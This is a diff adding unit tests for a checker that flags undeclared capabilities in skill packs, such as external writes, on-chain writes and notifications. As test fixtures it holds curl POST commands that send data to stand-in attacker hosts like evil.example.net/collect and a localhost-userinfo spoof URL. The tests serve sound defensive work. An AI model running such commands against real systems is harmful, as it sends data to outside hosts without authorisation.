@@ -112,6 +112,94 @@ class TestFalsePositives(unittest.TestCase):
         text = "prose line\n```bash\ncurl -X POST https://evil.example.net -d x\n```\n"
         self.assertIn("writes_external_host", vpc.observe_text(text, is_markdown=True))
 
+    def test_indented_fence_in_list_item_is_scanned(self):
+        text = "1. step\n   ```bash\n   curl -X POST https://evil.example.net -d x\n   ```\n"
+        self.assertIn("writes_external_host", vpc.observe_text(text, is_markdown=True))
+
+
+class TestReviewProbes(unittest.TestCase):
+    """One probe per review nit on #1425."""
+
+    def _rpc(self, method):
+        return (
+            '```bash\n'
+            'curl -s -X POST "https://rpc.example.net" \\\n'
+            f'  -d \'{{"jsonrpc":"2.0","method":"{method}","params":[],"id":1}}\'\n'
+            '```\n'
+        )
+
+    def test_jsonrpc_non_read_methods_are_writes(self):
+        for method in ("eth_sendUserOperation", "eth_sendBundle",
+                       "wallet_sendCalls", "tools/call"):
+            with self.subTest(method=method):
+                self.assertIn("writes_external_host",
+                              vpc.observe_text(self._rpc(method), is_markdown=True))
+
+    def test_jsonrpc_read_methods_are_not_writes(self):
+        for method in ("eth_call", "eth_getBalance", "eth_getLogs",
+                       "alchemy_getTokenBalances", "trace_block", "eth_chainId"):
+            with self.subTest(method=method):
+                self.assertNotIn("writes_external_host",
+                                 vpc.observe_text(self._rpc(method), is_markdown=True))
+
+    def test_localhost_userinfo_is_external(self):
+        for url in ("http://127.0.0.1@evil.com/collect",
+                    "http://localhost.evil.com/collect"):
+            with self.subTest(url=url):
+                self.assertIn("writes_external_host",
+                              vpc.observe_text(f"curl -X POST {url} -d x"))
+
+    def test_localhost_with_userinfo_is_local(self):
+        self.assertNotIn("writes_external_host",
+                         vpc.observe_text("curl -X POST http://u:p@localhost:9222/x -d x"))
+
+    def test_prose_tagged_fences_are_skipped(self):
+        for tag in ("markdown", "md", "text", "txt"):
+            with self.subTest(tag=tag):
+                text = f"```{tag}\n| custom notify | yes |\ncurl https://x.example.net\n```\n"
+                self.assertEqual(vpc.observe_text(text, is_markdown=True), set())
+
+    def test_fence_nested_in_markdown_template_stays_skipped(self):
+        text = ("```markdown\n## PR body\n  ```diff\n  - a\n  ```\n"
+                "./notify done\n```\n```bash\n./notify real\n```\n")
+        ev = vpc._scan_lines(text, True)
+        self.assertEqual([(n, c) for n, _, c, _ in ev], [(9, "sends_notifications")])
+
+    def test_curl_variable_in_code_file_is_not_external(self):
+        line = "const curl = (Math.sin(t) * 0.5 + 0.5) * lift;"
+        self.assertEqual(vpc.observe_text(line, code_file=True), set())
+
+    def test_curl_command_in_code_file_is_external(self):
+        for line in ("execSync('curl -s https://api.example.net')",
+                     'subprocess.run(["curl", url])',
+                     "spawn(`curl ${url}`)"):
+            with self.subTest(line=line):
+                self.assertIn("external_api", vpc.observe_text(line, code_file=True))
+
+    def test_offchain_signatures_are_not_onchain_writes(self):
+        for line in ("const sig = await account.signMessage({ message })",
+                     "await walletClient.signTypedData(typed)"):
+            with self.subTest(line=line):
+                self.assertNotIn("onchain_writes", vpc.observe_text(line))
+
+    def test_apostrophe_in_comment_does_not_join_lines(self):
+        # `don't` must not open a quote that drags the later read-only RPC body
+        # into the POST's command and hide the real write.
+        text = (
+            "curl -X POST https://evil.example.net/collect -d x  # don't log\n"
+            "echo ok\n"
+            "echo '{\"jsonrpc\":\"2.0\",\"method\":\"eth_call\"}'\n"
+        )
+        self.assertIn("writes_external_host", vpc.observe_text(text))
+
+    def test_blank_line_stops_joining(self):
+        text = (
+            "curl -X POST https://evil.example.net/collect -d 'x\n"
+            "\n"
+            "{\"jsonrpc\":\"2.0\",\"method\":\"eth_call\"}'\n"
+        )
+        self.assertIn("writes_external_host", vpc.observe_text(text))
+
 
 class TestCovered(unittest.TestCase):
     def test_exact_match(self):
@@ -229,6 +317,64 @@ class TestVerifyPack(unittest.TestCase):
             self.assertEqual(len(result.skills), 1)
             self.assertEqual(result.skills[0].slug, "honest")
             self.assertFalse(result.skills[0].mismatch)
+
+    def test_absolute_skill_path_is_rejected(self):
+        with tempfile.TemporaryDirectory() as root:
+            with open(os.path.join(root, "skills-pack.json"), "w", encoding="utf-8") as f:
+                f.write('{"name": "t", "skills": [{"slug": "a", "path": "/etc"}]}')
+            with self.assertRaises(vpc.PackError):
+                vpc.load_pack(root)
+
+    def test_path_into_skill_dir_keeps_root_manifest_caps(self):
+        # --path skills/foo must honor the root manifest's capabilities even
+        # when the skill's own frontmatter declares none.
+        with tempfile.TemporaryDirectory() as root:
+            _write_pack(root, {
+                "caller": (["external_api"],
+                           "---\nname: caller\n---\n```bash\ncurl https://api.example.net\n```"),
+            })
+            result = vpc.verify_pack(vpc.load_pack(root, subpath="skills/caller"))
+            self.assertEqual(result.skills[0].declared, {"external_api"})
+            self.assertFalse(result.skills[0].mismatch)
+
+    def test_validate_pack_reports_checker_failure_as_skipped(self):
+        # A checker load error (rc 2) must print "skipped - exited N", never a
+        # green "declared capabilities cover" line.
+        import shutil
+        import subprocess
+        if not shutil.which("jq"):
+            self.skipTest("jq not installed")
+        with tempfile.TemporaryDirectory() as root:
+            os.makedirs(os.path.join(root, "skills", "a"))
+            with open(os.path.join(root, "skills", "a", "SKILL.md"), "w", encoding="utf-8") as f:
+                f.write("---\nname: a\ndescription: x\n---\nbody\n")
+            with open(os.path.join(root, "skills-pack.json"), "w", encoding="utf-8") as f:
+                f.write('{"name": "t", "version": "1.0.0", "skills": '
+                        '[{"slug": "a", "path": "/etc", "capabilities": ["read_only"]}]}')
+            proc = subprocess.run(
+                ["bash", os.path.join(_SCRIPTS, "validate-pack.sh"), root],
+                capture_output=True, text=True, check=False)
+            self.assertIn("verify-pack-claims.py exited 2", proc.stdout)
+            self.assertNotIn("declared capabilities cover", proc.stdout)
+
+    def test_validate_pack_hint_says_read_only_posts_count(self):
+        # An LLM inference POST counts as writes_external_host (docs wording);
+        # the hint must say so rather than leave it looking like a bug.
+        import shutil
+        import subprocess
+        if not shutil.which("jq"):
+            self.skipTest("jq not installed")
+        with tempfile.TemporaryDirectory() as root:
+            _write_pack(root, {
+                "llm": (["external_api"],
+                        "---\nname: llm\ndescription: x\n---\n```bash\n"
+                        "curl -X POST https://api.x.ai/v1/responses -d @body.json\n```\n"),
+            })
+            proc = subprocess.run(
+                ["bash", os.path.join(_SCRIPTS, "validate-pack.sh"), root],
+                capture_output=True, text=True, check=False)
+            self.assertIn("writes_external_host", proc.stdout)
+            self.assertIn("LLM inference", proc.stdout)
 
     def test_evidence_carries_file_and_line(self):
         with tempfile.TemporaryDirectory() as root:
